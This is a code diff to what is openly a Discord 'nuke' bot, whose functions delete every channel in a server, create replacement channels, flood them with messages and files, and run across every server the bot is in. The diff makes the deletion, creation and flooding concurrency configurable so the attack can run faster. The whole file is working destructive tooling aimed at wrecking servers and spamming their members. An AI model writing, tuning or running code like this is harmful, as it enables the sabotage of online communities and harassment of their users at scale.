@@ -33,6 +33,7 @@ from settings import (
     get_server_name,
     keep_branding,
     load_guild_icon,
+    speed_knob,
 )
 
 TAG = "[NUKE]"
@@ -73,7 +74,7 @@ async def wipe(guild: discord.Guild) -> int:
     deleted, _ = await bounded_map(
         lambda channel: call(lambda: channel.delete(reason="nuke"), label=TAG),
         channels,
-        concurrency=16,
+        concurrency=speed_knob("nuke_concurrency", 16),
         label=f"{TAG} wipe",
         progress_every=25,
     )
@@ -89,7 +90,7 @@ async def rebuild(guild: discord.Guild) -> int:
     created, _ = await bounded_map(
         make,
         range(CHANNEL_COUNT),
-        concurrency=16,
+        concurrency=speed_knob("nuke_concurrency", 16),
         label=f"{TAG} create",
         progress_every=10,
     )
@@ -141,7 +142,7 @@ async def flood(guild: discord.Guild) -> int:
                 if wants_file:
                     attached += 1
 
-    await bounded_map(blast, channels, concurrency=min(64, max(1, len(channels))), label=f"{TAG} flood", progress_every=0)
+    await bounded_map(blast, channels, concurrency=min(speed_knob("flood_concurrency", 64), max(1, len(channels))), label=f"{TAG} flood", progress_every=0)
     log(TAG, f"sent {sent} messages")
     if every:
         log(TAG, f"attached {attached} file(s)")
@@ -162,7 +163,7 @@ async def on_ready() -> None:
     log(TAG, f"ready as {bot.user} — {len(bot.guilds)} guild(s)")
     guilds = list(bot.guilds)
     await bounded_map(
-        nuke_guild, guilds, concurrency=4, label=f"{TAG} guild", progress_every=0
+        nuke_guild, guilds, concurrency=speed_knob("guild_concurrency", 4), label=f"{TAG} guild", progress_every=0
     )
     log(TAG, "all guilds processed")
     # One pass is the whole job. Staying on the gateway afterwards keeps the
